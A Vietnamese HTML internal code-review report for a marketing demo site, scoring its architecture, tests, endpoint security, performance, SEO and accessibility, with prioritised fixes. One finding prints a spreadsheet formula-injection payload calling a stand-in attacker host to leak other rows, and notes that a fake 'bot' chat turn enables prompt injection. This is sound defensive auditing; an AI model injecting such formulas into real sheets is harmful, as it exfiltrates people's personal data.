@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Review toàn diện vtn-ui-demo-site — 15/12/2026</title>
+<style>
+  :root{--p:#5246F2;--lime:#C6E217;--red:#F24535;--red-ink:#bf372a;--ink:#333;--bg:#f0efff;--surface:#ECECF5;--muted:#5d5d6e}
+  *{box-sizing:border-box}
+  body{margin:0;font:16px/1.6 Roboto,system-ui,-apple-system,"Segoe UI",sans-serif;color:var(--ink);background:var(--bg)}
+  .wrap{max-width:1040px;margin:0 auto;padding:48px 24px 96px}
+  header.top{background:var(--p);color:#fff;border-radius:25px;padding:40px;position:relative;overflow:hidden}
+  header.top::after{content:"";position:absolute;right:-60px;top:-60px;width:220px;height:220px;border-radius:50%;background:rgba(198,226,23,.25)}
+  header.top h1{margin:0 0 8px;font-size:34px;font-weight:900;line-height:1.2}
+  header.top p{margin:0;opacity:.92}
+  .meta{display:flex;flex-wrap:wrap;gap:8px;margin-top:20px}
+  .chip{display:inline-block;padding:4px 12px;border-radius:999px;font-size:13px;font-weight:700;background:rgba(255,255,255,.16);color:#fff}
+  h2{font-size:25px;font-weight:900;color:var(--p);margin:56px 0 16px}
+  h3{font-size:18px;margin:0 0 6px}
+  .card{background:#fff;border-radius:18px;padding:24px;margin-bottom:16px;box-shadow:0 1px 0 rgba(82,70,242,.08)}
+  .grid{display:grid;gap:16px;grid-template-columns:repeat(auto-fit,minmax(220px,1fr))}
+  .kpi{background:#fff;border-radius:18px;padding:20px}
+  .kpi b{display:block;font-size:30px;font-weight:900;color:var(--p);line-height:1.1}
+  .kpi span{font-size:13px;color:var(--muted)}
+  table{width:100%;border-collapse:collapse;background:#fff;border-radius:18px;overflow:hidden}
+  th,td{text-align:left;padding:12px 16px;border-bottom:1px solid var(--surface);vertical-align:top;font-size:15px}
+  th{background:var(--surface);font-size:13px;text-transform:uppercase;letter-spacing:.04em}
+  .score{font-weight:900}
+  .bar{height:8px;border-radius:8px;background:var(--surface);margin-top:6px;overflow:hidden}
+  .bar i{display:block;height:100%;background:var(--p)}
+  .sev{display:inline-block;font-size:12px;font-weight:900;padding:2px 10px;border-radius:999px;margin-right:6px;vertical-align:2px}
+  .p0{background:var(--red);color:#fff}
+  .p1{background:var(--p);color:#fff}
+  .p2{background:var(--surface);color:var(--ink)}
+  .ok{background:var(--lime);color:var(--ink)}
+  .finding{border-left:5px solid var(--surface)}
+  .finding.f0{border-left-color:var(--red)}
+  .finding.f1{border-left-color:var(--p)}
+  code{font:13px/1.4 ui-monospace,SFMono-Regular,Menlo,monospace;background:var(--surface);padding:1px 6px;border-radius:6px}
+  .why{color:var(--muted);font-size:15px;margin:6px 0 0}
+  .fix{margin:8px 0 0;font-size:15px}
+  .fix::before{content:"→ Đề xuất: ";font-weight:700;color:var(--p)}
+  .decision{display:grid;grid-template-columns:40px 1fr;gap:12px;align-items:start}
+  .decision .n{width:40px;height:40px;border-radius:50%;background:var(--lime);display:grid;place-items:center;font-weight:900}
+  .q{font-weight:700}
+  .a{color:var(--p);font-weight:700}
+  ul.clean{margin:8px 0 0;padding-left:20px}
+  ul.clean li{margin:4px 0}
+  .dark{background:var(--ink);color:#fff;border-radius:25px;padding:32px}
+  .dark h2{color:var(--lime);margin-top:0}
+  .dark ol{margin:0;padding-left:20px}
+  .dark li{margin:10px 0}
+  .dark code{background:rgba(255,255,255,.12);color:#fff}
+  footer{margin-top:48px;font-size:13px;color:var(--muted)}
+  @media (max-width:640px){header.top{padding:28px}header.top h1{font-size:26px}th:nth-child(3),td:nth-child(3){display:none}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="top">
+  <h1>Review toàn diện vtn-ui-demo-site</h1>
+  <p>Báo cáo nội bộ cho team dev + PM · nhánh <code style="background:rgba(255,255,255,.15);color:#fff">fix-review-p0</code> @ <code style="background:rgba(255,255,255,.15);color:#fff">edfccd7</code></p>
+  <div class="meta">
+    <span class="chip">15/12/2026</span>
+    <span class="chip">Giai đoạn: demo duyệt UI</span>
+    <span class="chip">Endpoint chat + lead đang cắm key thật</span>
+  </div>
+</header>
+
+<h2>Tóm tắt</h2>
+<div class="card">
+  <p style="margin-top:0">Codebase <b>sạch và có kỷ luật hiếm thấy cho một site marketing</b>: logic nghiệp vụ tách thành hàm thuần có test (137 test / 20 file, đều pass), 7 ADR ghi rõ lý do, <code>CONTEXT.md</code> làm từ điển miền, palette có test tương phản tự động, SEO metadata đi qua một hàm duy nhất. Type-check và lint không có lỗi (3 cảnh báo nhỏ).</p>
+  <p style="margin-bottom:0">Rủi ro thật nằm ở <b>hai endpoint động</b>: vì demo đang cắm Gemini key và webhook Google Sheet thật, ai có link demo cũng có thể đốt quota Gemini, spam Sheet Lead, hoặc chèn công thức vào Sheet. Đây là nhóm <b>P0</b> duy nhất. Phần còn lại (ảnh nặng, khoá học chưa có route riêng, vùng chạm nhỏ trên mobile) là P1/P2 cần xong trước production.</p>
+</div>
+
+<div class="grid">
+  <div class="kpi"><b>137 / 137</b><span>test pass (Vitest, 0,5 s)</span></div>
+  <div class="kpi"><b>0</b><span>lỗi TypeScript · 0 lỗi ESLint (3 warning)</span></div>
+  <div class="kpi"><b>3</b><span>vấn đề P0 — đều ở /api/chat và /api/lead</span></div>
+  <div class="kpi"><b>~1,7 MB</b><span>ảnh tải ngay khi mở trang chủ (desktop)</span></div>
+</div>
+
+<h2>Chấm điểm theo phương diện</h2>
+<table>
+  <thead><tr><th>Phương diện</th><th style="width:150px">Điểm</th><th>Nhận xét ngắn</th></tr></thead>
+  <tbody>
+    <tr><td>Kiến trúc &amp; tổ chức code</td><td><span class="score">9/10</span><div class="bar"><i style="width:90%"></i></div></td><td>Server <code>page.tsx</code> + client page component; logic thuần ở <code>lib/</code>, provider được tiêm qua deps.</td></tr>
+    <tr><td>Kiểm thử</td><td><span class="score">8/10</span><div class="bar"><i style="width:80%"></i></div></td><td>Phủ tốt logic thuần và dữ liệu; chưa có test component/E2E nào.</td></tr>
+    <tr><td>Tài liệu &amp; quyết định</td><td><span class="score">9/10</span><div class="bar"><i style="width:90%"></i></div></td><td>AGENTS.md, CONTEXT.md, 7 ADR, data-model, ops doc. <code>.env.example</code> thiếu biến Lead.</td></tr>
+    <tr><td>Bảo mật endpoint</td><td><span class="score">4/10</span><div class="bar"><i style="width:40%"></i></div></td><td>Giữ key ở server đúng cách, nhưng không giới hạn đầu vào, không rate-limit, Sheet nhận công thức.</td></tr>
+    <tr><td>Hiệu năng</td><td><span class="score">5/10</span><div class="bar"><i style="width:50%"></i></div></td><td>51 <code>&lt;img&gt;</code> thô, PNG 440–715 KB, /khoa-hoc 52 ảnh không lazy.</td></tr>
+    <tr><td>SEO</td><td><span class="score">7/10</span><div class="bar"><i style="width:70%"></i></div></td><td>Mỗi trang đủ title/canonical/OG, sitemap, robots, JSON-LD Event. Thiếu trang riêng cho 21 khoá học.</td></tr>
+    <tr><td>Accessibility</td><td><span class="score">8/10</span><div class="bar"><i style="width:80%"></i></div></td><td>Mỗi trang đúng 1 <code>h1</code>, 0 ảnh thiếu alt, skip link, focus trap cho modal. Chấm phân trang 12×12 px.</td></tr>
+    <tr><td>UI/UX &amp; responsive</td><td><span class="score">8/10</span><div class="bar"><i style="width:80%"></i></div></td><td>Không tràn ngang ở 375 px; banner riêng cho mobile; đã đối chiếu bản dựng v0.3.</td></tr>
+    <tr><td>Nội dung &amp; dữ liệu</td><td><span class="score">7/10</span><div class="bar"><i style="width:70%"></i></div></td><td>Các đợt khai giảng đều còn hạn (2/2027–4/2027). Link mạng xã hội vẫn là placeholder (issue #97).</td></tr>
+  </tbody>
+</table>
+
+<h2>Các quyết định đã chốt khi grill</h2>
+<div class="card decision"><div class="n">1</div><div><div class="q">Site đang ở giai đoạn nào?</div><div class="a">Vẫn là demo duyệt UI.</div><p class="why">Vì vậy SEO và hiệu năng xếp P1 (trước production), không phải P0.</p></div></div>
+<div class="card decision"><div class="n">2</div><div><div class="q">Báo cáo viết cho ai?</div><div class="a">Team nội bộ (dev + PM).</div><p class="why">Giọng kỹ thuật, dẫn file:dòng, chia P0/P1/P2.</p></div></div>
+<div class="card decision"><div class="n">3</div><div><div class="q">Bản deploy demo có cắm GEMINI_API_KEY và LEAD_SHEET_WEBHOOK_URL thật không?</div><div class="a">Có.</div><p class="why">Nên lỗ hổng endpoint là P0 dù site vẫn là demo: link demo đã gửi ra ngoài và Sheet chứa dữ liệu cá nhân.</p></div></div>
+<div class="card decision"><div class="n">4</div><div><div class="q">ADR-0001 (khoá học không có route riêng)?</div><div class="a">Giữ cho demo, mở lại trước production.</div><p class="why">Ghi P1: viết ADR mới thay thế ADR-0001.</p></div></div>
+<div class="card decision"><div class="n">5</div><div><div class="q">Xử lý ảnh thế nào?</div><div class="a">Nén lại asset + lazy-load, giữ <code>&lt;img&gt;</code>.</div><p class="why">Rẻ và không đụng layout đã khớp bản dựng; không chuyển sang <code>next/image</code>.</p></div></div>
+
+<h2>Phát hiện chi tiết</h2>
+
+<h3 style="margin:24px 0 12px"><span class="sev p0">P0</span>Làm ngay, kể cả khi vẫn là demo</h3>
+
+<div class="card finding f0">
+  <h3>1. /api/chat không giới hạn đầu vào và không rate-limit → đốt quota Gemini</h3>
+  <p class="why"><code>app/api/chat/route.ts:13–16</code> nhận nguyên mảng <code>messages</code> từ client: không giới hạn số lượt, độ dài mỗi tin, cũng không kiểm tra <code>role</code>/<code>text</code> có đúng kiểu. Client có thể gửi lượt <code>role: "bot"</code> giả để dựng lịch sử hội thoại giả (prompt injection). Mỗi request còn kèm toàn bộ digest khoá học trong system prompt, nên một script lặp vài nghìn lần là hết free tier, và chat thật của khách rơi vào fallback.</p>
+  <p class="fix">Lọc trong <code>handleChatMessages</code> (để test được): tối đa ~20 lượt, ~1 000 ký tự/tin, lượt cuối bắt buộc là <code>user</code>, bỏ phần tử sai kiểu. Thêm rate-limit theo IP (Vercel KV/Upstash hoặc tạm dùng in-memory) và <code>AbortSignal.timeout</code> cho fetch Gemini.</p>
+</div>
+
+<div class="card finding f0">
+  <h3>2. Formula injection vào Google Sheet Lead</h3>
+  <p class="why"><code>lib/lead.ts:29</code> chỉ trim; Apps Script trong <code>docs/ops/lead-google-sheet.md</code> gọi <code>appendRow</code> thẳng. Một Lead có tên <code>=IMPORTXML("https://attacker/?"&amp;C2;"//a")</code> sẽ chạy khi người tư vấn mở Sheet, có thể làm lộ dữ liệu các dòng khác ra ngoài. Hiện chỉ có số điện thoại được bọc <code>'</code>.</p>
+  <p class="fix">Ở <code>validateLead</code>: giới hạn độ dài (tên ≤ 100, email ≤ 254, course/source ≤ 200) và thêm <code>'</code> trước mọi giá trị bắt đầu bằng <code>= + - @</code> hoặc tab/CR. Sửa luôn Apps Script mẫu để tự bọc lại (phòng thủ 2 lớp). Thêm test.</p>
+</div>
+
+<div class="card finding f0">
+  <h3>3. Webhook Apps Script mở công khai, không có bí mật chung; /api/lead không chống spam</h3>
+  <p class="why">Apps Script triển khai với quyền “Bất kỳ ai”, URL chỉ được giấu bằng cách để ở env server. Ai có URL (log, lộ env) cũng gửi thẳng được, bỏ qua mọi validate. Bản thân <code>/api/lead</code> cũng không có honeypot hay rate-limit, nên bot có thể làm Sheet đầy rác.</p>
+  <p class="fix">Thêm <code>LEAD_SHEET_SECRET</code>: route gửi kèm, Apps Script từ chối nếu sai. Thêm trường honeypot ẩn vào 3 form (consult modal, callback form, class consult) và rate-limit theo IP dùng chung cơ chế với P0-1.</p>
+</div>
+
+<h3 style="margin:32px 0 12px"><span class="sev p1">P1</span>Xong trước khi lên production</h3>
+
+<div class="card finding f1">
+  <h3>4. Khoá học không có URL riêng (ADR-0001)</h3>
+  <p class="why">21 khoá học là nội dung có giá trị SEO cao nhất nhưng chỉ tồn tại ở <code>/khoa-hoc?course=slug</code>; <code>app/sitemap.ts</code> ghi rõ không liệt kê. Google gần như không index trang theo query param. Ngay ADR-0001 cũng nói “chấp nhận được ở giai đoạn demo”.</p>
+  <p class="fix">Viết ADR-0008 thay thế ADR-0001: route <code>/khoa-hoc/[slug]</code> tái dùng Course Detail View, <code>generateStaticParams</code>, metadata riêng, JSON-LD <code>Course</code>, thêm vào sitemap; giữ <code>?course=</code> bằng redirect 308.</p>
+</div>
+
+<div class="card finding f1">
+  <h3>5. Ảnh nặng, thiếu lazy-load</h3>
+  <p class="why">Mở trang chủ là tải ngay 17 ảnh ≈ 1,7 MB. 8 thẻ bước HOME-09 là PNG 440–715 KB; <code>bannermobile-home01-headbanner.jpg</code> 1 MB; <code>public/images/hero-education.png</code> 1,6 MB. <code>/khoa-hoc</code> có 52 ảnh, không ảnh nào lazy; <code>/lien-he</code> cũng vậy.</p>
+  <p class="fix">Theo quyết định 5: chuyển PNG không cần trong suốt sang WebP/AVIF (giữ tên gốc + đuôi mới, cập nhật đường dẫn), đặt <code>loading="lazy"</code> + <code>decoding="async"</code> cho mọi ảnh dưới màn hình đầu, <code>fetchpriority="high"</code> cho Headbanner, khai báo <code>width</code>/<code>height</code> để tránh CLS. Mục tiêu: màn hình đầu tiên &lt; 500 KB ảnh.</p>
+</div>
+
+<div class="card finding f1">
+  <h3>6. Model Gemini mặc định có thể đã bị khai tử</h3>
+  <p class="why"><code>lib/gemini.ts:8</code> mặc định <code>gemini-2.0-flash</code>. Dòng 2.0 đã có lịch khai tử; nếu model bị tắt, mọi câu hỏi đều rơi vào fallback mà không ai biết, vì lỗi chỉ ghi vào log server. Ngoài ra API key nằm trong query string (<code>lib/gemini.ts:23</code>), dễ lọt vào log của proxy.</p>
+  <p class="fix">Kiểm tra model đang chạy trên bản deploy, chuyển sang model Flash hiện hành và đặt nó làm mặc định. Gửi key qua header <code>x-goog-api-key</code>.</p>
+</div>
+
+<div class="card finding f1">
+  <h3>7. Vùng chạm quá nhỏ trên mobile</h3>
+  <p class="why">Ở 375 px, trang chủ có 42 phần tử tương tác dưới 24 px: chấm phân trang ở <code>components/site/card-rail.tsx:66</code> chỉ 12×12 px, nút tìm kiếm 23×23 px. Không đạt WCAG 2.5.8 (tối thiểu 24×24), và khó bấm bằng ngón tay.</p>
+  <p class="fix">Giữ chấm 12 px về mặt hình ảnh nhưng mở rộng vùng bấm bằng padding/pseudo-element lên ≥ 24 px (lý tưởng là 44 px).</p>
+</div>
+
+<div class="card finding f1">
+  <h3>8. Nội dung còn chờ VTN (issue #97)</h3>
+  <p class="why">4 link mạng xã hội vẫn trỏ về <code>/</code> (<code>lib/data/site.ts:75–105</code>, <code>isPlaceholder: true</code>), khối số liệu CLASS-03 đang ẩn, còn 4 khoá chưa rõ thuộc danh mục nào.</p>
+  <p class="fix">PM thúc VTN theo checklist #97; dev không cần làm gì thêm, đã có cơ chế ẩn an toàn.</p>
+</div>
+
+<h3 style="margin:32px 0 12px"><span class="sev p2">P2</span>Vệ sinh và nợ kỹ thuật</h3>
+<div class="card">
+  <ul class="clean">
+    <li><code>.env.example</code> thiếu <code>LEAD_SHEET_WEBHOOK_URL</code> (và <code>LEAD_SHEET_SECRET</code> nếu làm P0-3).</li>
+    <li><code>next-env.d.ts</code> đang được git theo dõi dù đã nằm trong <code>.gitignore</code>: nên <code>git rm --cached</code>.</li>
+    <li>3 cảnh báo ESLint: 2 directive <code>eslint-disable</code> thừa (<code>career-banner.tsx:39</code>, <code>headbanner.tsx:84</code>), 1 <code>&lt;img&gt;</code> chưa khai báo ngoại lệ (<code>offer-card.tsx:38</code>). Nên tắt hẳn rule <code>@next/next/no-img-element</code> trong config, vì giữ <code>&lt;img&gt;</code> đã là quyết định có chủ đích (quyết định 5), thay vì rải ~20 comment disable.</li>
+    <li>Chưa có test component hay E2E. Gợi ý một bộ Playwright nhỏ cho 3 luồng tiền: gửi Lead, tìm khoá học → mở khoá, mở chat.</li>
+    <li>Chưa có CI. Nên có GitHub Action chạy <code>lint + tsc + test + build</code> cho mỗi PR.</li>
+    <li>Thư mục <code>html/</code> (mockup) và <code>public/images/hero-education.png</code> (1,6 MB): kiểm tra xem còn dùng không; nếu chỉ còn để tham chiếu thì có thể chuyển ra khỏi repo.</li>
+  </ul>
+</div>
+
+<h2>Điểm mạnh nên giữ</h2>
+<div class="grid">
+  <div class="card"><span class="sev ok">Kiến trúc</span><p class="why">Hàm thuần + dependency injection (<code>submitLead</code>, <code>handleChatMessages</code>) giúp nhánh lỗi test được mà không cần gọi mạng.</p></div>
+  <div class="card"><span class="sev ok">Không giả thành công</span><p class="why">Thiếu env thì <code>/api/lead</code> trả 503 và form báo lỗi, không bao giờ hiện “đã gửi” giả.</p></div>
+  <div class="card"><span class="sev ok">Design system có test</span><p class="why"><code>lib/palette.test.ts</code> kiểm tra mọi cặp màu chữ đạt AA.</p></div>
+  <div class="card"><span class="sev ok">SEO nền</span><p class="why"><code>pageMetadata()</code> tránh lỗi merge OG nông của Next; JSON-LD được escape <code>&lt;</code>.</p></div>
+  <div class="card"><span class="sev ok">Dữ liệu có ràng buộc</span><p class="why">Test bắt buộc mỗi bài nhật ký lớp học trỏ tới khoá + đợt có thật.</p></div>
+  <div class="card"><span class="sev ok">Tài liệu cho agent</span><p class="why">AGENTS.md + CONTEXT.md + ADR giúp người mới (hay AI) vào việc nhanh và không “sửa” nhầm quyết định có chủ đích.</p></div>
+</div>
+
+<h2 style="margin-bottom:16px">&nbsp;</h2>
+<div class="dark">
+  <h2>Thứ tự đề xuất</h2>
+  <ol>
+    <li><b>Tuần này (P0):</b> giới hạn đầu vào + timeout cho chat, chặn formula injection + giới hạn độ dài Lead, thêm secret cho Apps Script + honeypot. Cả ba có thể làm trong một PR, kèm test cho từng nhánh.</li>
+    <li><b>Kiểm tra ngay trên bản deploy:</b> model Gemini có còn trả lời không; Sheet Lead hiện đã có dòng rác chưa.</li>
+    <li><b>Trước production (P1):</b> ADR-0008 + route <code>/khoa-hoc/[slug]</code> → nén ảnh + lazy → vùng chạm mobile.</li>
+    <li><b>Song song (P2):</b> CI, dọn lint, <code>.env.example</code>, <code>next-env.d.ts</code>.</li>
+  </ol>
+</div>
+
+<footer>
+  Phương pháp: đọc mã nguồn và tài liệu; chạy <code>pnpm lint</code>, <code>pnpm test</code>, <code>tsc --noEmit</code>; chạy dev server, đo tài nguyên/ảnh/h1/alt trên 6 trang, kiểm tra tràn ngang và vùng chạm ở 375 px. Chưa đo Lighthouse trên bản production build, và chưa kiểm tra bản deploy thật.
+</footer>
+</div>
+</body>
+</html>
